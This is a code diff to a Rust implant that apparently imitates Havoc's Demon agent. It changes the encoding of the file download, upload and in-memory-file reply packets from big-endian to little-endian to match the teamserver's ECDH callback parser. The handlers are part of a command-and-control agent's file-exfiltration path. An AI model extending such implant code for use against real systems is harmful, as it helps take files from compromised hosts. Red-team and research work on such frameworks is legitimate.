@@ -16,8 +16,7 @@ use crate::download::{DOWNLOAD_MODE_OPEN, DownloadTracker};
 
 use super::{
     DispatchResult, MemFile, MemFileStore, Response, decode_utf16le_null, error_output_response,
-    parse_bytes_le, parse_u32_le, parse_u64_le, write_bytes_le, write_u32_be_always, write_u32_le,
-    write_utf16le, write_wstring_be,
+    parse_bytes_le, parse_u32_le, parse_u64_le, write_bytes_le, write_u32_le, write_utf16le,
 };
 
 // ─── COMMAND_FS (15) ─────────────────────────────────────────────────────────
@@ -296,10 +295,13 @@ pub(super) fn unix_secs_to_ymd_hm(secs: u64) -> (u32, u32, u32, u32, u32) {
 ///
 /// Incoming args (LE): `[file_path: bytes (UTF-16LE)]`
 ///
-/// Outgoing payload (BE):
+/// Outgoing payload (LE):
 /// ```text
 /// [subcmd=2: u32][mode=OPEN: u32][file_id: u32][file_size: u64][file_path: wstring]
 /// ```
+///
+/// 字段一律小端：teamserver 的 ECDH 回调由 `CallbackParser` 按小端解析，
+/// 只有外层信封（command_id/request_id/payload_len）保留大端。
 pub(super) fn handle_fs_download(
     subcmd_raw: u32,
     rest: &[u8],
@@ -343,13 +345,13 @@ pub(super) fn handle_fs_download(
 
     let file_id = downloads.add(file, request_id, file_size);
 
-    // Build OPEN header in big-endian (matching Demon PackageAddInt32/64/WString).
+    // OPEN 头按小端编码，与 teamserver 的 ECDH `CallbackParser` 读取约定一致。
     let mut out = Vec::new();
-    write_u32_be_always(&mut out, subcmd_raw);
-    write_u32_be_always(&mut out, DOWNLOAD_MODE_OPEN);
-    write_u32_be_always(&mut out, file_id);
-    out.extend_from_slice(&file_size.to_be_bytes()); // int64 BE
-    write_wstring_be(&mut out, &resolved);
+    write_u32_le(&mut out, subcmd_raw);
+    write_u32_le(&mut out, DOWNLOAD_MODE_OPEN);
+    write_u32_le(&mut out, file_id);
+    out.extend_from_slice(&file_size.to_le_bytes()); // int64 LE
+    write_utf16le(&mut out, &resolved);
 
     DispatchResult::Respond(Response::new(DemonCommand::CommandFs, out))
 }
@@ -363,7 +365,7 @@ pub(super) fn handle_fs_download(
 ///
 /// Incoming args (LE): `[file_path: bytes (UTF-16LE)][mem_file_id: u32]`
 ///
-/// Outgoing payload (BE): `[subcmd=3: u32][file_size: u32][file_path: wstring]`
+/// Outgoing payload (LE): `[subcmd=3: u32][file_size: u32][file_path: wstring]`
 pub(super) fn handle_fs_upload(
     subcmd_raw: u32,
     rest: &[u8],
@@ -425,9 +427,9 @@ pub(super) fn handle_fs_upload(
     mem_files.remove(&mem_file_id);
 
     let mut out = Vec::new();
-    write_u32_be_always(&mut out, subcmd_raw);
-    write_u32_be_always(&mut out, file_size);
-    write_wstring_be(&mut out, &path_str);
+    write_u32_le(&mut out, subcmd_raw);
+    write_u32_le(&mut out, file_size);
+    write_utf16le(&mut out, &path_str);
 
     DispatchResult::Respond(Response::new(DemonCommand::CommandFs, out))
 }
@@ -723,11 +725,11 @@ pub(super) fn handle_memfile(
 
 /// Build a `CommandMemFile` acknowledgement response.
 ///
-/// Payload (BE): `[mem_file_id: u32][success: u32 (1 = true, 0 = false)]`
+/// Payload (LE): `[mem_file_id: u32][success: u32 (1 = true, 0 = false)]`
 fn memfile_ack(mem_file_id: u32, request_id: u32, success: bool) -> DispatchResult {
     let mut out = Vec::new();
-    write_u32_be_always(&mut out, mem_file_id);
-    write_u32_be_always(&mut out, u32::from(success));
+    write_u32_le(&mut out, mem_file_id);
+    write_u32_le(&mut out, u32::from(success));
     DispatchResult::Respond(Response {
         command_id: u32::from(DemonCommand::CommandMemFile),
         request_id,
